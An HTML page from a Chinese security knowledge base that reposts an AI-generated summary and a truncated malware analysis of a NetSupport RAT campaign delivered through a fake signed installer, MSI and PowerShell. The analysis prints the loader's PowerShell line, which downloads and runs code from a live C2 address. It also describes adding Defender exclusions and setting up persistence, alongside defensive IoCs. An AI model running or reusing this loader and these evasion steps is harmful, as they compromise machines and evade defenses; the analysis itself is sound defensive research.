@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>伪装成合法软件的NetSupport RAT多阶段投递活动分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>伪装成合法软件的NetSupport RAT多阶段投递活动分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-16
+ · 作者：筱一 · <a href="https://xz.aliyun.com/news/91242" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：主机威胁检测、无文件攻击、LotL攻击、防御规避、恶意进程检测、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+本文是一篇典型的主机侧恶意样本深度分析报告。安全研究人员捕获一款伪装成由“无锡奥兰金属制品有限公司”签发的合法软件的恶意样本（数字签名已被颁发机构撤销），该样本实际为滥用商业远程管理工具NetSupport Manager实现远程控制的RAT投递活动，属于商业RAT滥用类威胁，与信令安全、移动通信安全、后量子密码及AI安全均无关，但与主机安全标签高度契合。
+
+【时间线】
+文章发布于2026-01-16，样本为近期捕获。攻击链时间顺序为：受害者执行伪装EXE → 在%temp%目录释放MSI安装包并由msiexec.exe加载 → MSI释放并执行PowerShell脚本 → PowerShell通过iex(DownloadString())外联http://72.5.42.128/captchav5.php下载第二阶段载荷 → 第二阶段脚本回传安装信号、创建安装目录、添加Defender排除项 → 基于IP地理位置判断下发诱饵PDF → 下载software.zip并部署NetSupport Manager客户端(client32.exe)静默运行 → 通过注册表启动项、启动目录等实现持久化。
+
+【攻击原理】
+1. 多阶段投递链：样本为Advanced Installer工具生成的EXE引导程序（PDB路径C:\ReleaseAI\win\Release\stubs\x86\ExternalUi.pdb，携带/?、/extract等命令行参数特征），运行后释放内嵌MSI安装包，MSI再释放PowerShell脚本从远程服务器拉取后续载荷，最终完成NetSupport RAT部署。
+2. 无文件攻击：第一阶段PowerShell使用iex((New-Object Net.WebClient).DownloadString(...))直接在内存中下载并执行远程代码，不在磁盘落地，属于典型的无文件攻击手法。
+3. LotL攻击（Living off the Land）：全程滥用合法工具与系统组件——Advanced Installer合法打包工具、Windows系统自带的msiexec.exe与PowerShell、商业合法的NetSupport Manager远程管理软件，大幅降低传统特征检测的命中率。
+
+【攻击详情】
+- 样本一：Your Application.exe（7955144字节，MD5：C2BEF465B757C54A87F3DF8004139C8E，SHA1：CF7AC22F45AEC593673B0F68CBCA3E81FC8F3B80），使用已撤销的“Wuxi Aulan Metal Co., Ltd.”数字签名，运行后以msiexec.exe /i方式在%temp%执行Your Application.msi。
+- 样本二：Your Application.msi（3657728字节，MD5：E9C5EFCDF37723B0E9FE28598F58D462），经ORCAMSI分析确认其释放并加载PowerShell脚本，同时在C:\Program Files (x86)\Your Company\Your Application目录释放空的RTF文件（Advanced Installer默认字符串）。
+- 第二阶段载荷（自http://72.5.42.128/captchav5.php下载，伪装为“Netsupport System Utility”系统维护脚本）：生成8位随机vid标识；向https://noveraitgroup.com/track.php回传安装开始信号；在%APPDATA%创建DA-BBA5799C-053C-4D9A-AEF3-72DFB5FB2112隐藏目录；通过Set-MpPreference -ExclusionProcess将client32.exe加入Windows Defender进程排除项；通过api.ipify.org获取本机公网IP、ipinfo.io查询国家代码；对US及欧盟国家（含AT、BE、DE、FR等27国）下发对应诱饵PDF并自动打开以迷惑用户；随后下载software.zip部署NetSupport Manager客户端。
+
+【攻击特征】
+1. 防御规避：盗用（已撤销）合法企业数字签名伪装可信来源；将RAT客户端进程加入Windows Defender排除项绕过杀毒检测；基于受害者IP地理位置动态下发诱饵PDF文档，实现地理感知的用户迷惑与检测规避。
+2. 持久化：综合使用Windows Defender排除项、注册表启动项和启动目录三类手段维持长期驻留。
+3. 恶意进程检测要点：关键恶意进程链为伪装EXE → msiexec.exe → powershell.exe（外联下载） → client32.exe（NetSupport RAT客户端，静默运行）；关键IoC包括C2地址72.5.42.128、noveraitgroup.com、%APPDATA%下的GUID样式目录及排除项路径。
+4. 主机威胁检测价值：报告完整呈现了从静态特征（签名状态、PDB、文件哈希）、MSI结构分析（ORCAMSI）到动态行为监控（文件释放、进程链、网络外联）的检测方法论，对主机侧威胁检测与狩猎具有直接参考价值。
+5. 未涉及横向移动与权限提升行为，亦无APT组织归属证据，故不匹配相应标签。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:24:47</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">概述
+近日，笔者捕获到一款传播并滥用商业NetSupport Manager管理工具进行远程控制的恶意样本。该样本伪装成由“无锡奥兰金属制品有限公司”签发的合法软件，目前其数字签名已被撤销。
+经深入分析发现，该恶意样本实际为Advanced Installer工具生成的EXE引导程序，运行后会释放内嵌的MSI安装包，MSI安装包运行后将释放PowerShell脚本从远程服务器下载后续多阶段载荷，最终实现NetSupport RAT的安装部署。
+梳理样本的核心恶意行为如下：
+利用多阶段PowerShell代码外联获取后续载荷；
+判断受害者IP国家代码，若国家代码为美国或欧盟国家，则动态下发诱饵PDF文档以迷惑用户；
+下载并部署NetSupport Manager客户端程序（client32.exe），并将其配置为静默运行；
+通过Windows Defender排除项、注册表启动项和启动目录实现持久化；
+Your Application.exe
+文件名称：Your Application.exe
+文件大小：7955144 字节
+文件版本：1.0.1
+MD5     ：C2BEF465B757C54A87F3DF8004139C8E
+SHA1    ：CF7AC22F45AEC593673B0F68CBCA3E81FC8F3B80
+CRC32   ：751DFFB0
+国内数字签名
+此样本使用的数字签名为：Wuxi Aulan Metal Co., Ltd.（无锡奥兰金属制品有限公司）
+进一步分析，发现此数字签名已被颁发机构撤销。
+相关截图如下：
+PDB
+此样本中携带了PDB信息为：C:\ReleaseAI\win\Release\stubs\x86\ExternalUi.pdb
+相关截图如下：
+关键行为监控
+尝试对此样本关键行为进行监控分析，发现此样本运行后，将在%temp%目录释放并运行Your Application.msi程序。
+Your Application.msi程序运行参数为：&#34;C:\Windows\system32\msiexec.exe&#34; /i &#34;C:\Users\admin\AppData\Local\Temp\Your Application.msi&#34; AI_SETUPEXEPATH=&#34;C:\Users\admin\Desktop\Your Application.exe&#34; SETUPEXEDIR=C:\Users\admin\Desktop\ EXE_CMD_LINE=&#34;/exenoupdates  /forcecleanup  /wintime 1768333185 &#34;
+相关代码截图如下：
+其他可疑代码
+进一步分析，笔者发现此样本除上述功能外，还存在大量其他可疑代码：InternetReadFile、FtpOpenFileW、FindResourceW、FindFirstFileW函数调用等。
+笔者尝试对上述可疑代码进行监控，却发现此类可疑代码并未被调用。
+相关代码截图如下：
+样本构造原理
+基于上述疑惑，笔者花了一点时间尝试琢磨此样本的构造原理：笔者怀疑此样本应该是由第三方程序打包生成的。
+进一步分析，笔者发现此样本中携带了多个疑似命令行参数的字符串。
+相关代码截图如下：
+结合网络调研及模拟尝试，笔者发现此样本实际是一款由Advanced Installer程序生成的EXE引导程序，携带“/?”参数即可查看命令行参数。
+相关截图如下：
+使用&#34;/extract&#34;参数即可导出此exe程序中的内置文件。
+相关截图如下：
+Your Application.msi
+文件名称：Your Application.msi
+文件大小：3657728 字节
+MD5     ：E9C5EFCDF37723B0E9FE28598F58D462
+SHA1    ：919F66CC85DEC2905FDFEAC6A9FC6E4A68557A50
+CRC32   ：C6D96B03
+释放Your Application1.cab
+使用ORCAMSI工具对Your Application.msi程序进行分析，发现此样本运行后将在C:\Program Files (x86)\Your Company\Your Application目录释放New Rich Text Document.rtf文件。
+进一步分析，发现New Rich Text Document.rtf文件的内容为空。
+备注：Your Company、Your Application、New Rich Text Document应该都是Advanced Installer程序生成EXE引导程序时的默认字符串。
+相关截图如下：
+加载执行powershell
+使用ORCAMSI工具对Your Application.msi程序进行分析，发现此样本运行后将释放并加载powershell脚本。
+相关截图如下：
+提取的原始powershell脚本内容如下：
+Flags1ParamsScript$vid = -join ((65..90) + (97..122) | Get-Random -Count 8 | % [\{][\[]char[\]]$_[\}]); iex((New-Object Net.WebClient).DownloadString(&#34;http://72.5.42.128/captchav5.php?vid=$vid&#34;)) ScriptPreambleparam(
+  [\[]alias(&#34;propFile&#34;)[\]]      [\[]Parameter(Mandatory=$true)[\]] [\[]string[\]] $msiPropOutFilePath
+ ,[\[]alias(&#34;propSep&#34;)[\]]       [\[]Parameter(Mandatory=$true)[\]] [\[]string[\]] $msiPropKVSeparator
+ ,[\[]alias(&#34;lineSep&#34;)[\]]       [\[]Parameter(Mandatory=$true)[\]] [\[]string[\]] $msiPropLineSeparator
+ ,[\[]alias(&#34;scriptFile&#34;)[\]]    [\[]Parameter(Mandatory=$true)[\]] [\[]string[\]] $userScriptFilePath
+ ,[\[]alias(&#34;scriptArgsFile&#34;)[\]][\[]Parameter(Mandatory=$false)[\]][\[]string[\]] $userScriptArgsFilePath
+ ,[\[]Parameter(Mandatory=$true)[\]]                          [\[]string[\]] $testPrefix
+ ,[\[]switch[\]]                                                       $isTest
+ )
+
+Fun
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
